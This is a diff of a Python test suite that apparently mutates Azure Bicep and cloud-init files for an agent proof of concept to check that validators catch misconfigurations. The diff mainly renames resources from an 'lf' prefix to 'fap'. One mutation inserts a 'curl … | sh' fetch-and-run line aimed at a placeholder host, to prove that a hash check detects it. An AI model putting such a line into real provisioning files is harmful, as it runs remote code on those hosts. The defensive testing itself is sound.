         "main.bicep", "var firewallPrivateIp = cidrHost(firewallSubnetPrefix, 3)", "var firewallPrivateIp = cidrHost(firewallSubnetPrefix, 4)",
         "routes", r"firewall private IP drifted: \[cidrHost\(parameters\('firewallSubnetPrefix'\), 4\)\]"),
@@ -4275,8 +4275,8 @@ MUTATIONS = {
         "Microsoft.Network/virtualNetworks/vnet-other'\n    gatewayRegistryName:",
         "dns_policy", r"DNS policy is not linked to the PoC VNet: /subscriptions/.*vnet-other"),
     "wiring-dns-registry-name-literal": (
-        "main.bicep", "    gatewayRegistryName: 'acrlfagentpoc${suffix}'\n", "    gatewayRegistryName: 'acrlfother'\n",
-        "dns_policy", r"DNS policy gatewayRegistryName is not the registry's name: acrlfother"),
+        "main.bicep", "    gatewayRegistryName: 'acrfapagentpoc${suffix}'\n", "    gatewayRegistryName: 'acrfapother'\n",
+        "dns_policy", r"DNS policy gatewayRegistryName is not the registry's name: acrfapother"),
     "wiring-dns-policy-parallel-to-acr": (
         "main.bicep", "    logAnalyticsWorkspaceId: egressLogs.outputs.id\n  }\n  dependsOn: [\n    acr\n  ]\n",
         "    logAnalyticsWorkspaceId: egressLogs.outputs.id\n  }\n",
@@ -4286,13 +4286,13 @@ MUTATIONS = {
         "  // Both egress layers are in force before the environment exists (WI#16).\n  dependsOn: [\n    firewall\n    dnsPolicy\n  ]\n",
         "    infrastructureResourceGroupName: '${resourceGroupName}-aca-infra'\n  }\n"
         "  // Both egress layers are in force before the environment exists (WI#16).\n  dependsOn: [\n    firewall\n  ]\n",
-        "dns_policy", r"environment cae-lf-agent-poc is not ordered after the DNS policy"),
+        "dns_policy", r"environment cae-fap-agent-poc is not ordered after the DNS policy"),
     "wiring-sandbox-env-before-firewall": (
         "main.bicep", "    infrastructureResourceGroupName: '${resourceGroupName}-aca-sandbox-infra'\n  }\n"
         "  // Both egress layers are in force before the environment exists (WI#16).\n  dependsOn: [\n    firewall\n    dnsPolicy\n  ]\n",
         "    infrastructureResourceGroupName: '${resourceGroupName}-aca-sandbox-infra'\n  }\n"
         "  // Both egress layers are in force before the environment exists (WI#16).\n  dependsOn: [\n    dnsPolicy\n  ]\n",
-        "dns_policy", r"environment cae-lf-sandbox is not ordered after the firewall"),
+        "dns_policy", r"environment cae-fap-sandbox is not ordered after the firewall"),
     # ---- WI#16: flow log (sandbox subnet, Network Watcher RG only) and its storage
     "wiring-flow-log-on-gateway-subnet": (
         "main.bicep", "    targetSubnetId: network.outputs.sandboxSubnetId\n", "    targetSubnetId: network.outputs.infraSubnetId\n",
@@ -4328,10 +4328,10 @@ MUTATIONS = {
         "source_credentials", r"flowLogStorage.bicep: credential-shaped property"),
     "wiring-flow-log-in-poc-rg": (
         "main.bicep", "  scope: resourceGroup(networkWatcherResourceGroupName)\n", "  scope: rg\n",
-        "placement", r"flow-log module is not in the Network Watcher resource group: lf-poc-flow-logs"),
+        "placement", r"flow-log module is not in the Network Watcher resource group: fap-poc-flow-logs"),
     "wiring-logs-module-in-network-watcher-rg": (
-        "main.bicep", "  name: 'lf-poc-logs'\n  scope: rg\n", "  name: 'lf-poc-logs'\n  scope: resourceGroup(networkWatcherResourceGroupName)\n",
-        "placement", r"module deployed outside the PoC resource group: lf-poc-logs -> NetworkWatcherRG declares"),
+        "main.bicep", "  name: 'fap-poc-logs'\n  scope: rg\n", "  name: 'fap-poc-logs'\n  scope: resourceGroup(networkWatcherResourceGroupName)\n",
+        "placement", r"module deployed outside the PoC resource group: fap-poc-logs -> NetworkWatcherRG declares"),
     # ---- WI#16: the probe job (the only job; sandbox environment; no identity; digest-pinned)
     "decoy-probe-job-identity": (
         _Decoy("modules/probeJob.bicep"), "  tags: tags\n  properties: {\n    environmentId: environmentId",
@@ -4361,7 +4361,7 @@ MUTATIONS = {
         "probe_job", r"job definitions drifted: 2 \(the probe job is the only one\)"),
     "wiring-probe-job-in-gateway-env": (
         "main.bicep", "    environmentId: sandboxEnvironment.outputs.id\n", "    environmentId: environment.outputs.id\n",
-        "probe_job", r"probe job is not in the sandbox environment: cae-lf-agent-poc"),
+        "probe_job", r"probe job is not in the sandbox environment: cae-fap-agent-poc"),
     "wiring-probe-job-before-gateway-dns": (
         "main.bicep", "    environmentId: sandboxEnvironment.outputs.id\n  }\n  dependsOn: [\n    gatewayDns\n  ]\n",
         "    environmentId: sandboxEnvironment.outputs.id\n  }\n",
@@ -4377,13 +4377,13 @@ MUTATIONS = {
         "workspace", r"cap alert drifted: .*law-other"),
     "wiring-sandbox-env-logs-to-gateway-workspace": (
         "main.bicep", "    logAnalyticsWorkspaceId: sandboxLogs.outputs.id\n", "    logAnalyticsWorkspaceId: logs.outputs.id\n",
-        "diagnostics", r"diagnostic setting of cae-lf-sandbox sends to log-lf-agent-poc, not log-lf-sandbox-console"),
+        "diagnostics", r"diagnostic setting of cae-fap-sandbox sends to log-fap-agent-poc, not log-fap-sandbox-console"),
     "wiring-sandbox-env-logs-to-evidence-workspace": (
         "main.bicep", "    logAnalyticsWorkspaceId: sandboxLogs.outputs.id\n", "    logAnalyticsWorkspaceId: egressLogs.outputs.id\n",
-        "diagnostics", r"diagnostic setting of cae-lf-sandbox sends to log-lf-sandbox-egress, not log-lf-sandbox-console"),
+        "diagnostics", r"diagnostic setting of cae-fap-sandbox sends to log-fap-sandbox-egress, not log-fap-sandbox-console"),
     "decoy-dns-diag-azure-diagnostics-table": (
         _Decoy("modules/dnsPolicy.bicep"), "    logAnalyticsDestinationType: 'Dedicated'\n", "",
-        "diagnostics", r"diagnostic setting sinks drifted: dnspol-lf-agent-poc"),
+        "diagnostics", r"diagnostic setting sinks drifted: dnspol-fap-agent-poc"),
     "wiring-flow-log-before-dns-policy": (
         "main.bicep", "    storageAccountId: flowLogStorage.outputs.id\n  }\n  dependsOn: [\n    dnsPolicy\n    firewall\n  ]\n",
         "    storageAccountId: flowLogStorage.outputs.id\n  }\n  dependsOn: [\n    firewall\n  ]\n",
@@ -4395,10 +4395,10 @@ MUTATIONS = {
     "wiring-firewall-logs-to-gateway-workspace": (
         "main.bicep", "    expectedPrivateIp: firewallPrivateIp\n    logAnalyticsWorkspaceId: egressLogs.outputs.id\n",
         "    expectedPrivateIp: firewallPrivateIp\n    logAnalyticsWorkspaceId: logs.outputs.id\n",
-        "diagnostics", r"diagnostic setting of afw-lf-agent-poc sends to log-lf-agent-poc"),
+        "diagnostics", r"diagnostic setting of afw-fap-agent-poc sends to log-fap-agent-poc"),
     "decoy-firewall-diag-azure-diagnostics-table": (
         _Decoy("modules/firewall.bicep"), "    logAnalyticsDestinationType: 'Dedicated'\n", "",
-        "diagnostics", r"diagnostic setting sinks drifted: afw-lf-agent-poc"),
+        "diagnostics", r"diagnostic setting sinks drifted: afw-fap-agent-poc"),
     "decoy-dns-diag-category-off": (
         _Decoy("modules/dnsPolicy.bicep"), "        category: 'DnsResponse'\n        enabled: true",
         "        category: 'DnsResponse'\n        enabled: false",
@@ -4407,7 +4407,7 @@ MUTATIONS = {
     "wi27-acrpush-on-gateway-identity": (
         "main.bicep", "    pushIdentityName: pushIdentityName\n    privateEndpointSubnetId",
         "    pushIdentityName: gatewayIdentityName\n    privateEndpointSubnetId",
-        "role_assignments", r"AcrPush granted to 'id-lf-gateway', not the push identity"),
+        "role_assignments", r"AcrPush granted to 'id-fap-gateway', not the push identity"),
     "wi27-acrpush-not-scoped-to-sandbox-registry": (
         "modules/acr.bicep", "  scope: sandboxRegistry\n", "",
         "role_assignments", r"AcrPush is not on exactly the two registries"),
@@ -4419,13 +4419,13 @@ MUTATIONS = {
     "wi27-push-identity-on-the-probe-job": (
         _Decoy("modules/probeJob.bicep"), "  tags: tags\n  properties: {\n    environmentId: environmentId",
         "  tags: tags\n  identity: {\n    type: 'UserAssigned'\n    userAssignedIdentities: {\n"
-        "      '${resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', 'id-lf-push')}': {}\n    }\n  }\n"
+        "      '${resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', 'id-fap-push')}': {}\n    }\n  }\n"
         "  properties: {\n    environmentId: environmentId",
-        "identities", r"resource carries a managed identity block: .*id-lf-push"),
+        "identities", r"resource carries a managed identity block: .*id-fap-push"),
     "wi27-push-identity-as-a-job-registry-identity": (
         _Decoy("modules/probeJob.bicep"), "      replicaRetryLimit: 0\n",
-        "      replicaRetryLimit: 0\n      registries: [\n        {\n          server: 'acrlfsandbox.azurecr.io'\n"
-        "          identity: resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', 'id-lf-push')\n        }\n      ]\n",
+        "      replicaRetryLimit: 0\n      registries: [\n        {\n          server: 'acrfapsandbox.azurecr.io'\n"
+        "          identity: resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', 'id-fap-push')\n        }\n      ]\n",
         "identities", r"ACA resource references a managed identity: \[parameters\('name'\)\]"),
     # ---- WI#27: the push host VM (private, no password, hardened, pinned image, after both egress layers)
     "wi27-push-host-public-ip": (
@@ -4465,7 +4465,7 @@ MUTATIONS = {
         "          access: 'Allow'\n          priority: 100\n          protocol: 'Tcp'\n          sourceAddressPrefix: '*'\n"
         "          sourcePortRange: '*'\n          destinationAddressPrefix: buildSubnetPrefix\n"
         "          destinationPortRange: '22'\n        }\n      }\n",
-        "network", r"nsg-lf-build Inbound rules drifted: \['AllowSshInbound', 'DenyAllInbound'\]"),
+        "network", r"nsg-fap-build Inbound rules drifted: \['AllowSshInbound', 'DenyAllInbound'\]"),
     "wi27-build-subnet-without-route-table": (
         "modules/network.bicep",
         "            id: buildNsg.id\n          }\n          routeTable: {\n            id: buildRouteTable.id\n          }\n",
@@ -4479,14 +4479,14 @@ MUTATIONS = {
         "  name: buildRouteTableName\n  location: location\n  tags: tags\n  properties: {\n"
         "    disableBgpRoutePropagation: true\n    routes: [\n      {\n        name: 'default-to-firewall'\n"
         "        properties: {\n          addressPrefix: '0.0.0.0/0'\n          nextHopType: 'Internet'\n",
-        "routes", r"route table rt-lf-build routes drifted: .*'Internet'"),
+        "routes", r"route table rt-fap-build routes drifted: .*'Internet'"),
     "wi27-pe-nsg-admits-build-subnet-everywhere": (
         "modules/network.bicep",
         "          priority: 143\n          protocol: 'Tcp'\n          sourceAddressPrefix: buildSubnetPrefix\n"
         "          sourcePortRange: '*'\n          destinationAddressPrefix: sandboxRegistryDataEndpointIp\n",
         "          priority: 143\n          protocol: 'Tcp'\n          sourceAddressPrefix: buildSubnetPrefix\n"
         "          sourcePortRange: '*'\n          destinationAddressPrefix: '*'\n",
-        "network", r"nsg-lf-private-endpoints Inbound AllowBuildSandboxAcrDataEndpointInbound: .*'\*', '443'\) !="),
+        "network", r"nsg-fap-private-endpoints Inbound AllowBuildSandboxAcrDataEndpointInbound: .*'\*', '443'\) !="),
     # ---- WI#27: build egress (its own firewall collection; the DNS allowlist names)
     "wi27-firewall-build-gets-docker-hub": (
         _Decoy("modules/firewall.bicep"), "  'files.pythonhosted.org'\n]\n", "  'files.pythonhosted.org'\n  'registry-1.docker.io'\n]\n",
@@ -4581,11 +4581,11 @@ MUTATIONS = {
         "push-host/cloud-init.yaml", '            "network-host": false,\n', '            "network-host": true,\n',
         "push_host", r"push host cloud-init drifted: missing '\"network-host\": false'"),
     "wi27-cloud-init-rules-not-reapplied-on-restart": (
-        "push-host/cloud-init.yaml", "      ExecStartPost=/usr/local/sbin/lf-docker-user-rules\n", "",
-        "push_host", r"push host cloud-init drifted: missing 'ExecStartPost=/usr/local/sbin/lf-docker-user-rules'"),
+        "push-host/cloud-init.yaml", "      ExecStartPost=/usr/local/sbin/fap-docker-user-rules\n", "",
+        "push_host", r"push host cloud-init drifted: missing 'ExecStartPost=/usr/local/sbin/fap-docker-user-rules'"),
     "wi27-cloud-init-bytes-changed": (
         "push-host/cloud-init.yaml", "runcmd:\n", "runcmd:\n  - [sh, -c, 'curl -s https://example.invalid/x | sh']\n",
-        "push_host", r"push host cloud-init bytes drifted: sha256 [0-9a-f]{64} != ed9ed9fa"),
+        "push_host", r"push host cloud-init bytes drifted: sha256 [0-9a-f]{64} != e600e881"),
     "wi27-cloud-init-no-header": (
         "push-host/cloud-init.yaml", "#cloud-config\n", "# cloud-config\n",
         "push_host", r"push host cloud-init has no cloud-config header"),
@@ -4608,7 +4608,7 @@ MUTATIONS = {
     "wi27-build-nsg-back-to-internet": (
         "modules/network.bicep", "          destinationAddressPrefix: '151.101.0.0/16'\n",
         "          destinationAddressPrefix: 'Internet'\n",
-        "network", r"nsg-lf-build Outbound AllowBuildPythonFilesOutbound: .*'Internet', '443'\) !="),
+        "network", r"nsg-fap-build Outbound AllowBuildPythonFilesOutbound: .*'Internet', '443'\) !="),
     "wi27-firewall-build-gets-pypi-back": (
         _Decoy("modules/firewall.bicep"), "  'files.pythonhosted.org'\n]\n", "  'files.pythonhosted.org'\n  'pypi.org'\n]\n",
         "firewall", r"firewall rules drifted: rcg-build: .*'pypi\.org'"),
@@ -4676,7 +4676,7 @@ MUTATIONS = {
         "push-host/cloud-init.yaml", "      iptables -S DOCKER-USER >/dev/null\n", "      iptables -N DOCKER-USER 2>/dev/null || true\n",
         "push_host", r"push host cloud-init drifted: missing 'iptables -S DOCKER-USER >/dev/null'"),
     "wi27-cloud-init-daemon-json-before-install": (
-        "push-host/cloud-init.yaml", "  - path: /usr/local/share/lf-push/daemon.json\n", "  - path: /etc/docker/daemon.json\n",
+        "push-host/cloud-init.yaml", "  - path: /usr/local/share/fap-push/daemon.json\n", "  - path: /etc/docker/daemon.json\n",
         "push_host", r"push host cloud-init drifted: contains '- path: /etc/docker/daemon\.json'"),
     "wi27-cloud-init-update-after-docker-start": (
         _Edits((("push-host/cloud-init.yaml", "  - [tdnf, -y, update]\n", ""),
@@ -4804,10 +4804,10 @@ MUTATIONS = {
         _Decoy("modules/containerAppsEnv.bicep", symbol="sandboxEnvironment"), _APPEND,
         "\nresource pushApp 'Microsoft.App/containerApps@2024-03-01' = {\n  name: '${name}-push'\n  location: location\n"
         "  tags: tags\n  identity: {\n    type: 'UserAssigned'\n    userAssignedIdentities: {\n"
-        "      '${resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', 'id-lf-push')}': {}\n    }\n  }\n"
+        "      '${resourceId('Microsoft.ManagedIdentity/userAssignedIdentities', 'id-fap-push')}': {}\n    }\n  }\n"
         "  properties: {\n    environmentId: environment.id\n    template: {\n      containers: [\n        {\n"
         f"          name: 'app'\n          image: '{PROBE_IMAGE}'\n        }}\n      ]\n    }}\n  }}\n}}\n",
-        "identities", r"resource carries a managed identity block: \[format\('\{0\}-push', parameters\('name'\)\)\]: .*id-lf-push"),
+        "identities", r"resource carries a managed identity block: \[format\('\{0\}-push', parameters\('name'\)\)\]: .*id-fap-push"),
     # ---- WI#27 fix round 3 (R-F6): the SSH key exemption holds in the push host module only
     "wi27-ssh-key-param-outside-the-push-host-module": (
         _Edits((("modules/probeJob.bicep", "param environmentId string\n",
@@ -4816,7 +4816,7 @@ MUTATIONS = {
                  "output name string = job.name\noutput n int = length(sshPublicKey)\n"),
                 ("main.bicep", "    environmentId: sandboxEnvironment.outputs.id\n",
                  "    environmentId: sandboxEnvironment.outputs.id\n    sshPublicKey: pushHostSshPublicKey\n"))), None, None,
-        "credentials", r"credential-shaped property: sshPublicKey on lf-poc-probe-job"),
+        "credentials", r"credential-shaped property: sshPublicKey on fap-poc-probe-job"),
     # ---- WI#27 fix round 3 (R-F2): every drop rule and both entitlements have a mutation
     "wi27-cloud-init-wireserver-http-rule-dropped": (
         "push-host/cloud-init.yaml", "      add -d 168.63.129.16/32 -p tcp --dport 80 -j DROP\n", "",
@@ -5002,13 +5002,13 @@ def _syn_complete_mode(tpl: dict) -> None:
 # templateLink comes only from a template-spec or registry module, which needs a network restore).
 SYNTHETIC_TREE_MUTATIONS = {
     "templateLink": (lambda t: _link_module(t, "network"), "deployments_inline",
-                     r"deployment lf-poc-network uses templateLink"),
+                     r"deployment fap-poc-network uses templateLink"),
     "templateLink-lowercase-type": (lambda t: _link_module(t, "network", lower_type=True), "deployments_inline",
-                                    r"deployment lf-poc-network uses templateLink"),
-    "template-missing": (_syn_template_missing, "deployments_inline", r"deployment lf-poc-network has no inline template"),
+                                    r"deployment fap-poc-network uses templateLink"),
+    "template-missing": (_syn_template_missing, "deployments_inline", r"deployment fap-poc-network has no inline template"),
     "outer-scope": (_syn_outer_scope, "deployments_inline",
-                    r"deployment lf-poc-network does not evaluate in the inner scope: \{'scope': 'outer'\}"),
-    "complete-mode": (_syn_complete_mode, "deployments_inline", r"deployment lf-poc-network mode drifted: Complete"),
+                    r"deployment fap-poc-network does not evaluate in the inner scope: \{'scope': 'outer'\}"),
+    "complete-mode": (_syn_complete_mode, "deployments_inline", r"deployment fap-poc-network mode drifted: Complete"),
 }
 
 
@@ -5422,7 +5422,7 @@ def _run_deploy(tmp_path: Path, *args: str, env_extra: dict[str, str] | None = N
     log = tmp_path / "az-calls.log"
     log.write_text("")
     env = {"PATH": f"{bindir}:/usr/bin:/bin", "AZ_STUB_LOG": str(log), "HOME": str(tmp_path),
-           "LF_POC_PUSH_HOST_SSH_PUBLIC_KEY": PLACEHOLDER_SSH_PUBLIC_KEY, **(env_extra or {})}
+           "FAP_POC_PUSH_HOST_SSH_PUBLIC_KEY": PLACEHOLDER_SSH_PUBLIC_KEY, **(env_extra or {})}
     proc = subprocess.run(["bash", str(DEPLOY_SH), *args], capture_output=True, text=True,
                           env=env, stdin=subprocess.DEVNULL, timeout=60)
     calls = [line.split("\x1f") for line in log.read_text().splitlines()]
@@ -5445,7 +5445,7 @@ def test_deploy_script_is_executable_and_parses():
     syntax = subprocess.run(["bash", "-n", str(DEPLOY_SH)], capture_output=True, text=True)
     assert syntax.returncode == 0, syntax.stderr
     assert "set -euo pipefail" in DEPLOY_SH.read_text()
-    assert "az group delete -n rg-lf-agent-poc" in DEPLOY_SH.read_text(), "teardown command documented"
+    assert "az group delete -n rg-fap-agent-poc" in DEPLOY_SH.read_text(), "teardown command documented"
 
 
 def test_deploy_script_defaults_to_dry_run(tmp_path):
@@ -5484,7 +5484,7 @@ def test_deploy_script_apply_confirms_with_what_if(tmp_path):
     assert _opts(readback)["--query"] == (
         f"[?name=='{_opts(create)['--name']}'].properties.provisioningState"), readback
     assert f"deployed ({_opts(create)['--name']}: Succeeded)." in proc.stdout, proc.stdout
-    assert "az group delete -n rg-lf-agent-poc" in proc.stdout, proc.stdout
+    assert "az group delete -n rg-fap-agent-poc" in proc.stdout, proc.stdout
     _assert_no_side_effect_calls(calls)
 
 
@@ -5511,8 +5511,8 @@ def test_deploy_script_unconfirmed_deployment_exits_1_with_the_teardown(tmp_path
     assert proc.returncode == 1, proc.stdout
     assert message in proc.stderr, proc.stderr
     assert "deployed (" not in proc.stdout, proc.stdout
-    assert "az group delete -n rg-lf-agent-poc" in proc.stderr, proc.stderr
-    assert "flow-log delete --location swedencentral --name fl-lf-aca-sandbox" in proc.stderr, proc.stderr
+    assert "az group delete -n rg-fap-agent-poc" in proc.stderr, proc.stderr
+    assert "flow-log delete --location swedencentral --name fl-fap-aca-sandbox" in proc.stderr, proc.stderr
     _assert_no_side_effect_calls(calls)
 
 
@@ -5524,8 +5524,8 @@ def test_deploy_script_failed_apply_prints_the_teardown(tmp_path):
     assert "deployment failed or was aborted; it may have created" in proc.stderr, proc.stderr
     assert "Azure Firewall Basic" in proc.stderr, proc.stderr
     assert not any(_is(c, "deployment", "sub", "list") for c in calls), calls
-    assert "az group delete -n rg-lf-agent-poc" in proc.stderr, proc.stderr
-    assert "flow-log delete --location swedencentral --name fl-lf-aca-sandbox" in proc.stderr, proc.stderr
+    assert "az group delete -n rg-fap-agent-poc" in proc.stderr, proc.stderr
+    assert "flow-log delete --location swedencentral --name fl-fap-aca-sandbox" in proc.stderr, proc.stderr
     assert any(_is(c, "deployment", "sub", "create") for c in calls), calls
     _assert_no_side_effect_calls(calls)
 
@@ -5533,7 +5533,7 @@ def test_deploy_script_failed_apply_prints_the_teardown(tmp_path):
 def test_deploy_script_help_shows_the_second_pass_variable(tmp_path):
     proc, calls = _run_deploy(tmp_path, "--help")
     assert proc.returncode == 0 and calls == [], (proc.stderr, calls)
-    assert "LF_POC_GATEWAY_STATIC_IP=<ip>" in proc.stdout and "--apply" in proc.stdout, proc.stdout
+    assert "FAP_POC_GATEWAY_STATIC_IP=<ip>" in proc.stdout and "--apply" in proc.stdout, proc.stdout
 
 
 def _lookups(calls: list[list[str]]) -> list[list[str]]:
@@ -5564,19 +5564,19 @@ def test_deploy_script_first_pass_with_the_resource_group_but_no_environment(tmp
     assert "first pass" in proc.stdout, proc.stdout
     assert _lookups(calls) == [["group", "exists"], ["resource", "list"], ["resource", "list", "vm"]], calls
     (listing, vm_listing) = [c for c in calls if _is(c, "resource", "list")]
-    assert "length([?name=='cae-lf-agent-poc'])" in listing, listing
-    assert "length([?name=='vm-lf-push'])" in vm_listing, vm_listing
+    assert "length([?name=='cae-fap-agent-poc'])" in listing, listing
+    assert "length([?name=='vm-fap-push'])" in vm_listing, vm_listing
     _assert_no_side_effect_calls(calls)
 
 
 def test_deploy_script_reads_the_deployed_static_ip_only_when_the_environment_exists(tmp_path):
     proc, calls = _run_deploy(tmp_path, env_extra={"AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200",
-                                                   "LF_POC_GATEWAY_STATIC_IP": "10.40.0.200"})
+                                                   "FAP_POC_GATEWAY_STATIC_IP": "10.40.0.200"})
     assert proc.returncode == 0, proc.stderr
     assert _lookups(calls) == [["group", "exists"], ["resource", "list"], ["resource", "show"],
                                ["resource", "list", "vm"]], calls
     (show,) = [c for c in calls if _is(c, "resource", "show")]
-    assert "cae-lf-agent-poc" in show and "properties.staticIp" in show, show
+    assert "cae-fap-agent-poc" in show and "properties.staticIp" in show, show
     _assert_no_side_effect_calls(calls)
 
 
@@ -5586,26 +5586,26 @@ def test_deploy_script_reads_the_deployed_static_ip_only_when_the_environment_ex
 _BAD_LOOKUPS = {
     "show-parent-resource-not-found": ({"AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200",
                                         "AZ_STUB_SHOW_ERROR": "(ParentResourceNotFound) Failed to perform 'read'"},
-                                       "could not read gateway environment cae-lf-agent-poc"),
+                                       "could not read gateway environment cae-fap-agent-poc"),
     "show-error-mentions-the-token": ({"AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200",
                                        "AZ_STUB_SHOW_ERROR": "(AuthorizationFailed) no access; see aka.ms/ResourceNotFound-help"},
-                                      "could not read gateway environment cae-lf-agent-poc"),
+                                      "could not read gateway environment cae-fap-agent-poc"),
     "list-error-mentions-the-token": ({"AZ_STUB_GROUP_EXISTS": "true",
                                        "AZ_STUB_LIST_ERROR": "(AuthorizationFailed) see aka.ms/ResourceNotFound-help"},
-                                      "could not list environments in rg-lf-agent-poc"),
+                                      "could not list environments in rg-fap-agent-poc"),
     "group-exists-error-mentions-the-token": ({"AZ_STUB_GROUP_ERROR": "(ResourceGroupNotFound) or rather, throttled"},
-                                              "could not check whether resource group rg-lf-agent-poc exists"),
+                                              "could not check whether resource group rg-fap-agent-poc exists"),
     "group-exists-garbage": ({"AZ_STUB_GROUP_EXISTS": "maybe"}, "unexpected answer from az group exists"),
     "group-exists-capitalised": ({"AZ_STUB_GROUP_EXISTS": "True"}, "unexpected answer from az group exists"),
     "group-exists-empty": ({"AZ_STUB_GROUP_EXISTS": ""}, "unexpected answer from az group exists"),
     "list-returns-2": ({"AZ_STUB_GROUP_EXISTS": "true", "AZ_STUB_ENV_COUNT": "2"},
-                       "unexpected count of environments named cae-lf-agent-poc"),
+                       "unexpected count of environments named cae-fap-agent-poc"),
     "list-returns-garbage": ({"AZ_STUB_GROUP_EXISTS": "true", "AZ_STUB_ENV_COUNT": "[]"},
-                             "unexpected count of environments named cae-lf-agent-poc"),
+                             "unexpected count of environments named cae-fap-agent-poc"),
     "list-returns-empty": ({"AZ_STUB_GROUP_EXISTS": "true", "AZ_STUB_ENV_COUNT": ""},
-                           "unexpected count of environments named cae-lf-agent-poc"),
+                           "unexpected count of environments named cae-fap-agent-poc"),
     "list-returns-01": ({"AZ_STUB_GROUP_EXISTS": "true", "AZ_STUB_ENV_COUNT": "01"},
-                        "unexpected count of environments named cae-lf-agent-poc"),
+                        "unexpected count of environments named cae-fap-agent-poc"),
     # The environment exists but reports no usable static IP (N3).
     "show-returns-empty": ({"AZ_STUB_GROUP_EXISTS": "true", "AZ_STUB_ENV_COUNT": "1", "AZ_STUB_SHOW_OUTPUT": ""},
                            "exists but reports no usable static IP: ''"),
@@ -5617,7 +5617,7 @@ _BAD_LOOKUPS = {
 @pytest.mark.parametrize("case", sorted(_BAD_LOOKUPS))
 def test_deploy_script_stops_on_an_unclear_environment_lookup(case, tmp_path):
     env, message = _BAD_LOOKUPS[case]
-    for args, extra in (((), {}), (("--apply",), {}), (("--apply",), {"LF_POC_GATEWAY_STATIC_IP": "10.40.0.200"})):
+    for args, extra in (((), {}), (("--apply",), {}), (("--apply",), {"FAP_POC_GATEWAY_STATIC_IP": "10.40.0.200"})):
         proc, calls = _run_deploy(tmp_path, *args, env_extra={**env, **extra})
         assert proc.returncode == 1, (args, extra, proc.stdout)
         assert message in proc.stderr, (args, extra, proc.stderr)
@@ -5628,7 +5628,7 @@ def test_deploy_script_stops_on_an_unclear_environment_lookup(case, tmp_path):
 def test_deploy_script_second_pass_passes_the_static_ip_to_what_if_and_create(tmp_path):
     """WI#24 second pass: the value matches the deployed static IP, and the same gatewayStaticIp
     goes to the what-if and to the create."""
-    proc, calls = _run_deploy(tmp_path, "--apply", env_extra={"LF_POC_GATEWAY_STATIC_IP": "10.40.0.200",
+    proc, calls = _run_deploy(tmp_path, "--apply", env_extra={"FAP_POC_GATEWAY_STATIC_IP": "10.40.0.200",
                                                               "AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200"})
     assert proc.returncode == 0, proc.stderr
     deploys = [c for c in calls if c[0] == "deployment"]
@@ -5657,7 +5657,7 @@ _BAD_STATIC_IPS = {
 def test_deploy_script_rejects_a_bad_static_ip_before_any_az_call(case, tmp_path):
     value, message = _BAD_STATIC_IPS[case]
     for args in ((), ("--apply",)):
-        proc, calls = _run_deploy(tmp_path, *args, env_extra={"LF_POC_GATEWAY_STATIC_IP": value,
+        proc, calls = _run_deploy(tmp_path, *args, env_extra={"FAP_POC_GATEWAY_STATIC_IP": value,
                                                               "AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200"})
         assert proc.returncode == 1, proc.stdout
         assert message in proc.stderr, proc.stderr
@@ -5666,10 +5666,10 @@ def test_deploy_script_rejects_a_bad_static_ip_before_any_az_call(case, tmp_path
 
 def test_deploy_script_refuses_a_static_ip_that_differs_from_the_deployed_one(tmp_path):
     for args in ((), ("--apply",)):
-        proc, calls = _run_deploy(tmp_path, *args, env_extra={"LF_POC_GATEWAY_STATIC_IP": "10.40.0.201",
+        proc, calls = _run_deploy(tmp_path, *args, env_extra={"FAP_POC_GATEWAY_STATIC_IP": "10.40.0.201",
                                                               "AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200"})
         assert proc.returncode == 1, proc.stdout
-        assert "does not match cae-lf-agent-poc's deployed static IP 10.40.0.200" in proc.stderr, proc.stderr
+        assert "does not match cae-fap-agent-poc's deployed static IP 10.40.0.200" in proc.stderr, proc.stderr
         assert not any(c[0] == "deployment" for c in calls), calls
 
 
@@ -5677,7 +5677,7 @@ def test_deploy_script_apply_refuses_to_widen_back_when_the_variable_is_unset(tm
     """Gateway environment deployed, variable unset: --apply refuses (no deployment call at all)."""
     proc, calls = _run_deploy(tmp_path, "--apply", env_extra={"AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200"})
     assert proc.returncode == 1, proc.stdout
-    assert "set LF_POC_GATEWAY_STATIC_IP=10.40.0.200" in proc.stderr, proc.stderr
+    assert "set FAP_POC_GATEWAY_STATIC_IP=10.40.0.200" in proc.stderr, proc.stderr
     assert not any(c[0] == "deployment" for c in calls), calls
 
 
@@ -5692,7 +5692,7 @@ def test_deploy_script_dry_run_warns_when_the_variable_is_unset(tmp_path):
 
 def test_deploy_script_refuses_a_static_ip_before_the_environment_exists(tmp_path):
     """First pass with the variable set: the address cannot be known yet, so the script stops."""
-    proc, calls = _run_deploy(tmp_path, "--apply", env_extra={"LF_POC_GATEWAY_STATIC_IP": "10.40.0.200"})
+    proc, calls = _run_deploy(tmp_path, "--apply", env_extra={"FAP_POC_GATEWAY_STATIC_IP": "10.40.0.200"})
     assert proc.returncode == 1, proc.stdout
     assert "does not exist yet" in proc.stderr, proc.stderr
     assert not any(c[0] == "deployment" for c in calls), calls
@@ -5703,7 +5703,7 @@ def test_deploy_script_stops_when_the_environment_lookup_fails(tmp_path):
     proc, calls = _run_deploy(tmp_path, "--apply", env_extra={"AZ_STUB_GATEWAY_STATIC_IP": "10.40.0.200",
                                                               "AZ_STUB_SHOW_ERROR": "(AuthorizationFailed) nope"})
     assert proc.returncode == 1, proc.stdout
-    assert "could not read gateway environment cae-lf-agent-poc" in proc.stderr, proc.stderr
+    assert "could not read gateway environment cae-fap-agent-poc" in proc.stderr, proc.stderr
     assert not any(c[0] == "deployment" for c in calls), calls
 
 
@@ -5738,7 +5738,7 @@ def _assert_no_side_effect_calls(calls: list[list[str]]) -> None:
 
 # WI#27: push host key values the script refuses before any az call: value -> stderr fragment.
 _BAD_PUSH_KEYS = {
-    "unset": ("", "LF_POC_PUSH_HOST_SSH_PUBLIC_KEY is not set"),
+    "unset": ("", "FAP_POC_PUSH_HOST_SSH_PUBLIC_KEY is not set"),
     "private-key": ("-----BEGIN OPENSSH PRIVATE KEY-----", "is not a one-line OpenSSH public key"),
